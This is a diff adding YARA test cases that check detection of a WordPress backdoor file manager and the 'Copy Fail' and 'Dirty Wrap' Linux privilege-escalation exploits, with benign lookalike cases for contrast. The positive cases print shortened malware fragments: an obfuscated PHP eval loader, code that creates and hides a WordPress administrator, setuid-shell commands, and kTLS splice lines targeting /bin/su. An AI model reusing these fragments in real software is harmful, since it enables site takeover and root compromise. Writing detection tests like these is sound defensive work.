@@ -1,0 +1,93 @@
+rules: wp-rocket-dirty-wrap-copy-fail.yar
+cases:
+  - name: wrapped file manager (start and end of the captured file, payload shortened)
+    expect: [CYFAR_MALWARE_Silasloit_File_Manager]
+    content: |
+      <?php $a='base'.'64_decode';$b='gzin'.'flate';$c='=cR/e8McUc'.'VX0U8mZlkslkuU6mi8rX27ilJPybb1L1';@eval($b($a(strrev($c))));
+  - name: plain file manager, first lines with an example marker value
+    expect: [CYFAR_MALWARE_Silasloit_File_Manager]
+    content: |
+      <?php $GLOBALS['RLFM_ISO']=1;$GLOBALS['RLFM_ROOT_FORCED']=dirname(__FILE__);
+      $RLFM_MARK='RLFM_00000000';
+      if(isset($_GET['ping'])){header('Content-Type: text/plain');echo $RLFM_MARK;exit;}
+      function fsm_h($s){return htmlspecialchars((string)$s,ENT_QUOTES,'UTF-8');}
+  - name: decoded file manager with the marker renamed
+    expect: [CYFAR_MALWARE_Silasloit_File_Manager]
+    content: |
+      <?php $M='X_1';
+      function sl_wpadmin($login,$pass,$email){ $uid=wp_insert_user(array('user_login'=>$login,'role'=>'administrator')); }
+      function sl_diag_step($n){ return $n; }
+      echo '<span>silas@fm:~$</span><input id="termIn">';
+  - name: plugin that the file manager writes to hide its administrator
+    expect: [CYFAR_MALWARE_Silasloit_File_Manager]
+    content: |
+      <?php
+      add_action('pre_user_query', function($q){
+          global $wpdb;
+          $q->query_where .= ' AND '.$wpdb->users.'.ID NOT IN (SELECT user_id FROM '.$wpdb->usermeta." WHERE meta_key='_sl_hidden_admin' AND meta_value='1')";
+      });
+  - name: triage script that only names the user meta key
+    expect: []
+    content: |
+      out=$(grepfiles "$roots" -F '_sl_hidden_admin' -type f -name '*.php')
+      each "plugin that hides a WordPress administrator (check wp_usermeta for the key _sl_hidden_admin)" found "$out"
+  - name: ordinary must-use plugin that filters the user query
+    expect: []
+    content: |
+      <?php
+      add_action('pre_user_query', function($q){
+          global $wpdb;
+          $q->query_where .= " AND {$wpdb->users}.user_status = 0";
+      });
+  - name: ordinary PHP that inflates a cached page
+    expect: []
+    content: |
+      <?php $page = gzinflate(base64_decode($row['body'])); echo $page;
+      if (isset($_GET['ping'])) { echo 'pong'; exit; }
+  - name: another obfuscated PHP file with eval and strrev but a different wrapper
+    expect: []
+    content: |
+      <?php $k=strrev('edoced_46esab'); eval(gzinflate($k('y0nNyVEoSy0qzszPAwA=')));
+  - name: Copy Fail build (ELF header and its message strings)
+    expect: [CYFAR_EXPLOIT_CopyFail_Setuid_Patcher]
+    chunks:
+      - hex: "7f454c4602010100000000000000000003003e00"
+      - "usage: %s [--check] <setuid target>\0CHECK=YES target=%s\n\0CHECK=NO target=%s\n\0PATCH_FAIL target=%s\n\0"
+      - "cp /bin/bash ./.rb\0chmod 4755 ./.rb\0EXPLOIT_DONE target=%s rc=%d\n\0"
+  - name: the same strings in a text file are not a build
+    expect: []
+    content: |
+      Notes: the tool prints CHECK=YES target=%s or CHECK=NO target=%s, then PATCH_FAIL target=%s
+      or EXPLOIT_DONE target=%s rc=%d. It runs cp /bin/bash ./.rb and chmod 4755 ./.rb.
+  - name: ELF with one of the strings only
+    expect: []
+    chunks:
+      - hex: "7f454c4602010100000000000000000003003e00"
+      - "backup: cp /bin/bash ./.rb failed\0"
+  - name: Dirty Wrap ELF build (header and step messages)
+    expect: [CYFAR_EXPLOIT_DirtyWrap_Su_Page_Cache]
+    chunks:
+      - hex: "7f454c4602010100000000000000000003003e00"
+      - "kTLS page-cache corruption local privesc\0[*] Attaching TCP_ULP: tls\0setsockopt TCP_ULP tls\0setsockopt TLS_TX\0"
+      - "splice pipe->sock (su)\0[+] /bin/su now runs your code from cache\0"
+  - name: Dirty Wrap in Python (lines from the script sent in a request)
+    expect: [CYFAR_EXPLOIT_DirtyWrap_Su_Page_Cache]
+    content: |
+      libc = ctypes.CDLL(None, use_errno=True)
+      _splice = libc.splice
+      _vmsplice = libc.vmsplice
+      TARGET_CANDIDATES = ("/bin/su", "/usr/bin/su")
+      sock.setsockopt(SOL_TCP, TCP_ULP, b"tls")
+      sock.setsockopt(SOL_TLS, TLS_TX, TLS_CRYPTO_INFO)
+  - name: ordinary Python that turns on kernel TLS for a server socket
+    expect: []
+    content: |
+      import socket
+      TCP_ULP = 31
+      sock.setsockopt(SOL_TCP, TCP_ULP, b"tls")
+      sock.sendall(b"hello")
+  - name: ELF of a TLS test tool with two of the messages
+    expect: []
+    chunks:
+      - hex: "7f454c4602010100000000000000000003003e00"
+      - "setsockopt TCP_ULP tls\0setsockopt TLS_TX\0ktls selftest ok\0"
